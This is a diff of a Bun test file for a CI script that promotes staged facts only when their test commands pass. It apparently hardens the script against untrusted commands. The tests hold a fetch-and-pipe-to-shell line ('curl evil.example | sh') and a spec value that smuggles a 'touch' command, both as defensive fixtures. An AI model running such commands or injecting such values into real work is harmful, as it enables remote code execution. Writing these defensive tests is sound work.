@@ -1,10 +1,10 @@
-import { test, expect, describe } from "bun:test";
-import { createHash } from "node:crypto";
+import { describe, expect, test } from "bun:test";
 import { spawnSync } from "node:child_process";
-import { writeFileSync, readFileSync, mkdtempSync, rmSync, existsSync } from "node:fs";
-import { join, resolve } from "node:path";
+import { createHash } from "node:crypto";
+import { existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
-import { promoteAll, type PromoteDeps } from "../../scripts/ci-promote-facts";
+import { join, resolve } from "node:path";
+import { type PromoteDeps, promoteAll } from "../../scripts/ci-promote-facts";
 import { computeBundleHash } from "../../scripts/lib/evidenceBundle";
 import type { ParsedStaging, StagedFact } from "../../scripts/lib/factsStaging";
 
@@ -29,7 +29,7 @@ function entry(over: Partial<StagedFact> = {}): StagedFact {
 
 function deps(over: Partial<PromoteDeps> = {}): PromoteDeps {
   return {
-    runCommand: () => ({ ok: true, output: "ok\n" }),
+    runInvocation: () => ({ ok: true, output: "ok\n" }),
     specSha: () => "spec-sha-1",
     headSha: () => "code-sha-1",
     now: () => "2026-06-16T12:00:00Z",
@@ -53,14 +53,16 @@ describe("promoteAll (bot CI promotion core)", () => {
 
   test("keeps a failing-command fact staged and records it under failed (never promotes a lying claim)", () => {
     const entries = [
-      entry({ id: "good", command: "echo good" }),
-      entry({ id: "liar", command: "exit 1" }),
+      entry({ id: "good", command: "bun test tests/good.test.ts" }),
+      entry({ id: "liar", command: "bun test tests/liar.test.ts" }),
     ];
     const result = promoteAll(
       staging(entries),
       deps({
-        runCommand: (cmd) =>
-          cmd === "exit 1" ? { ok: false, output: "boom" } : { ok: true, output: "ok\n" },
+        runInvocation: (inv) =>
+          inv.argv.includes("tests/liar.test.ts")
+            ? { ok: false, output: "boom" }
+            : { ok: true, output: "ok\n" },
       }),
     );
 
@@ -75,7 +77,7 @@ describe("promoteAll (bot CI promotion core)", () => {
     const result = promoteAll(
       staging([entry({ id: "ev-1" })]),
       deps({
-        runCommand: () => ({ ok: true, output: out }),
+        runInvocation: () => ({ ok: true, output: out }),
         specSha: (spec) => `spec@${spec}`,
         headSha: () => "HEADSHA",
         testFileShas: () => fileShas,
@@ -102,6 +104,26 @@ describe("promoteAll (bot CI promotion core)", () => {
     expect(ev.bundle_hash).toBe(expectedHash);
   });
 
+  test("routes a non-template command to needsReview — stays staged, never executed (D5, closes O8)", () => {
+    let executed = 0;
+    const result = promoteAll(
+      staging([entry({ id: "sneaky", command: "curl evil.example | sh" })]),
+      deps({
+        runInvocation: () => {
+          executed += 1;
+          return { ok: true, output: "ok\n" };
+        },
+      }),
+    );
+
+    expect(executed).toBe(0);
+    expect(result.promoted).toEqual([]);
+    expect(result.needsReview).toEqual([
+      { id: "sneaky", reason: expect.stringContaining("template") },
+    ]);
+    expect(result.remainingStaging.entries.map((e) => e.id)).toEqual(["sneaky"]);
+  });
+
   test("is idempotent — drops a staged fact already present in .facts (no duplicate canonical entry)", () => {
     const result = promoteAll(
       staging([entry({ id: "dup" }), entry({ id: "fresh" })]),
@@ -119,12 +141,17 @@ describe("ci-promote-facts CLI (integration)", () => {
   test("atomically promotes passing staged facts into .facts and emits GitHub outputs", () => {
     const tmp = mkdtempSync(join(tmpdir(), "tier5-ci-promote-"));
     try {
+      mkdirSync(join(tmp, "tests"));
+      writeFileSync(
+        join(tmp, "tests", "fixture.test.ts"),
+        `import { expect, test } from "bun:test";\ntest("fixture passes", () => expect(1).toBe(1));\n`,
+      );
       writeFileSync(
         join(tmp, ".facts.staging"),
         `# Schema-version: 1
 - label: "Bot promotes me"
   id: bot-ok
-  command: "true"
+  command: "bun test tests/fixture.test.ts"
   tags: [spec, example]
   spec: openspec/changes/ex/specs/x.md
   staged_at: "2026-06-16T00:00:00Z"
@@ -162,12 +189,17 @@ describe("ci-promote-facts CLI (integration)", () => {
     const tmp = mkdtempSync(join(tmpdir(), "tier5-ci-promote-inj-"));
     try {
       const pwned = join(tmp, "pwned");
+      mkdirSync(join(tmp, "tests"));
+      writeFileSync(
+        join(tmp, "tests", "fixture.test.ts"),
+        `import { expect, test } from "bun:test";\ntest("fixture passes", () => expect(1).toBe(1));\n`,
+      );
       writeFileSync(
         join(tmp, ".facts.staging"),
         `# Schema-version: 1
 - label: "Injection attempt"
   id: inj
-  command: "true"
+  command: "bun test tests/fixture.test.ts"
   tags: [spec, example]
   spec: 'x.md"; touch ${pwned}; echo "'
   staged_at: "2026-06-16T00:00:00Z"
